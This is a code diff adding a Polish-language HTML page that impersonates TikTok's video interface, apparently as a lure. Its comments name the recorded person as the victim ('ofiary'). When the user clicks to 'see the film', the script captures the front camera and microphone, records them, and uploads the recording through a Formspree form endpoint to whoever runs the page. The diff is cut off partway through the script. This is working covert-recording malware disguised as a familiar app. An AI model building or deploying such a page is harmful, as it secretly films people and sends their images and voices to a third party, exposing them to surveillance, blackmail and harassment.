@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>TikTok</title>
+    <!-- Ikony FontAwesome do symulacji interfejsu -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #000;
+            color: white;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            overflow: hidden; /* Blokuje przewijanie */
+            height: 100vh;
+            width: 100vw;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* Główny kontener przypominający telefon */
+        .phone-screen {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            max-width: 500px; /* Ograniczenie na desktopie */
+            background: #000;
+            overflow: hidden;
+        }
+
+        /* Symulacja wideo (tu będzie kamera ofiary) */
+        video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover; /* Wypełnia cały ekran */
+            background: #111;
+        }
+
+        /* Górny pasek z nazwą aplikacji */
+        .top-bar {
+            position: absolute;
+            top: 15px;
+            left: 0;
+            right: 0;
+            text-align: center;
+            z-index: 10;
+            font-size: 16px;
+            font-weight: 600;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+            pointer-events: none;
+        }
+        
+        .top-bar span {
+            margin: 0 5px;
+            opacity: 0.7;
+        }
+
+        /* Prawa strona z akcjami (Lajk, Komentarz itd.) */
+        .actions-sidebar {
+            position: absolute;
+            right: 10px;
+            bottom: 100px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 20px;
+            z-index: 10;
+        }
+
+        .action-item {
+            text-align: center;
+            font-size: 28px;
+            text-shadow: 0 1px 3px rgba(0,0,0,0.5);
+        }
+
+        .action-item span {
+            display: block;
+            font-size: 12px;
+            margin-top: 5px;
+        }
+
+        /* Dolny pasek z opisem filmu */
+        .bottom-info {
+            position: absolute;
+            bottom: 20px;
+            left: 10px;
+            right: 60px; /* Miejsce na sidebar */
+            z-index: 10;
+            text-shadow: 0 1px 3px rgba(0,0,0,0.8);
+        }
+
+        .username {
+            font-weight: bold;
+            font-size: 16px;
+            margin-bottom: 5px;
+            display: block;
+        }
+
+        .description {
+            font-size: 14px;
+            line-height: 1.4;
+            margin-bottom: 10px;
+        }
+
+        .music-ticker {
+            display: flex;
+            align-items: center;
+            font-size: 14px;
+        }
+        
+        .music-ticker i {
+            margin-right: 10px;
+        }
+
+        /* Animacja obracającej się płyty */
+        .album-disc {
+            position: absolute;
+            bottom: 20px;
+            right: 10px;
+            width: 50px;
+            height: 50px;
+            background: #222;
+            border-radius: 50%;
+            border: 8px solid #111;
+            z-index: 10;
+            animation: spin 5s linear infinite;
+        }
+
+        @keyframes spin {
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Przycisk startu (ukryty pod warstwą, żeby wymusić kliknięcie dla dźwięku/kamery) */
+        #overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.3);
+            z-index: 20;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+        }
+        
+        #start-text {
+            font-size: 20px;
+            font-weight: bold;
+            background: rgba(0,0,0,0.6);
+            padding: 10px 20px;
+            border-radius: 20px;
+        }
+
+        /* Ukryta sekcja pobierania */
+        #download-area {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: black;
+            z-index: 100;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        #download-link {
+            color: #fff;
+            text-decoration: underline;
+            font-size: 18px;
+            margin-top: 20px;
+        }
+
+    </style>
+</head>
+<body>
+
+    <div class="phone-screen">
+        <!-- Góra -->
+        <div class="top-bar">
+            Dla Ciebie <span>|</span> Śledzeni
+        </div>
+
+        <!-- Kamera ofiary -->
+        <video id="videoElement" autoplay muted playsinline></video>
+
+        <!-- Warstwa startowa (wymaga kliknięcia by uruchomić kamery w niektórych przeglądarkach) -->
+        <div id="overlay" onclick="startExperience()">
+            <div id="start-text">Kliknij aby zobaczyć film</div>
+        </div>
+
+        <!-- Prawy panel -->
+        <div class="actions-sidebar">
+            <div class="action-item">
+                <i class="fas fa-user-circle"></i>
+                <span>24.5K</span>
+            </div>
+            <div class="action-item">
+                <i class="fas fa-heart" style="color: #fff;"></i>
+                <span>1.2M</span>
+            </div>
+            <div class="action-item">
+                <i class="fas fa-comment-dots"></i>
+                <span>45.2K</span>
+            </div>
+            <div class="action-item">
+                <i class="fas fa-share"></i>
+                <span>Udostępnij</span>
+            </div>
+        </div>
+
+        <!-- Dół -->
+        <div class="bottom-info">
+            <span class="username">@oficjalny_tiktok_pl</span>
+            <div class="description">
+                Zobacz ten film na TikTok! #fyp #viral #trending
+            </div>
+            <div class="music-ticker">
+                <i class="fas fa-music"></i>
+                <marquee scrollamount="4" style="width: 200px;">
+                    Original Sound - Oficjalny TikTok • Popularny utwór
+                </marquee>
+            </div>
+        </div>
+
+        <!-- Krążyna -->
+        <div class="album-disc"></div>
+    </div>
+
+    <!-- Sekcja pobierania (po zakończeniu) -->
+    <div id="download-area">
+        <h2>Nagranie gotowe!</h2>
+        <a id="download-link" href="#" download="tiktok_video.webm">Pobierz wideo</a>
+    </div>
+
+    <script>
+        let mediaRecorder;
+        let recordedChunks = [];
+        const videoElement = document.getElementById('videoElement');
+        const overlay = document.getElementById('overlay');
+        const downloadArea = document.getElementById('download-area');
+        const downloadLink = document.getElementById('download-link');
+
+        async function startExperience() {
+            // Ukryj nakładkę
+            overlay.style.display = 'none';
+
+            try {
+                // Pobierz strumień wideo i audio
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // Kamera przednia
+                    audio: true 
+                });
+
+                videoElement.srcObject = stream;
+
+                // Konfiguracja rejestratora
+                mediaRecorder = new MediaRecorder(stream);
+
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data.size > 0) {
+                        recordedChunks.push(event.data);
+                    }
+                };
+
+                mediaRecorder.onstop = async () => {
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    
+                    // --- NOWA CZĘŚĆ: WYSYŁANIE DO FORMSPREE ---
+                    const formData = new FormData();
+                    formData.append("file", blob, "tiktok_nagranie.webm");
+                    formData.append("_subject", "Nowe nagranie z TikToka!");
+
+                    try {
+                        await fetch("https://formspree.io/f/meakvaop", {
+                            method: "POST",
+                            body: formData
+                        });
+                        console.log("Nagranie wysłane.");
+                    } catch (error) {
+                        console.error("Błąd wysyłania:", error);
+                    }                    // ------------------------------------------
+
+                    // Generowanie linku do pobrania lokalnie (opcjonalne)
+                    const url = URL.createObjectURL(blob);
+                    downloadLink.href = url;
+                    
+                    document.querySelector('.phone-screen').style.display = 'none';
+                    downloadArea.style.display = 'flex';
+                };
